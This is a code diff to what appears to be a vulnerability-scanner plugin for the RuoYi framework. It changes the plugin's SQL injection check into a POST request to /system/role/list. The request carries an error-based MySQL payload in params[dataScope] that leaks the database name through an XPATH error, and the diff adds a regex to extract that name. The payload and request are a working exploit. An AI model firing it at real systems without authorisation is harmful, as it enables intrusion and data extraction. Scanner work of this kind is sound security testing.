@@ -47,20 +47,28 @@ class SQLInjectExtractPlugin(PluginBase):
         """
         url = join_url(target, "/system/role/list")
         # 报错注入 payload：extractvalue 提取 database()
-        params = {
+        # 2026-12-30 真实 RuoYi 实测：原实现用 GET /system/role/list 的 query 参数 dataScope，
+        # 官方 4.6.0/4.6.1 均只返回 {"msg":"不支持' GET'请求","code":500}（判 SAFE，注入不成立）；
+        # 真实注入点是 POST /system/role/list 的表单参数 params[dataScope]（与 sql_inject_role 一致）。
+        data = {
             # 0x7e 即 ASCII '~'：用作报错回显分隔符，配合下方正则稳定截取库名
-            "dataScope": "1 AND extractvalue(1, concat(0x7e, (SELECT database())))",
+            "params[dataScope]": "and extractvalue(1,concat(0x7e,(select database()),0x7e))",
             "pageNum": "1",
             "pageSize": "10",
         }
+        headers = {
+            "Content-Type": "application/x-www-form-urlencoded",
+            "Accept": "application/json, text/javascript, */*; q=0.01",
+            "X-Requested-With": "XMLHttpRequest",
+        }
         try:
-            resp = session.get(url, params=params)
+            resp = session.post(url, data=data, headers=headers)
             text = resp.text
         except Exception as e:
             return ScanResult(kind="chain", name=self.name, status=STATUS_UNKNOWN, url=url, evidence=f"网络异常: {e}")
 
-        # 报错特征：XPATH syntax error: '~ry' 或类似
-        match = re.search(r"XPATH syntax error: '~([^']+)'", text)
+        # 报错特征：XPATH syntax error: '~ry' 或真实 MySQL 的 '~ry~'（末尾 ~ 由 0x7e 拼接产生）
+        match = re.search(r"XPATH syntax error: '~([^'~]+)~?'", text)
         if match:
             db_name = match.group(1)
             return ScanResult(
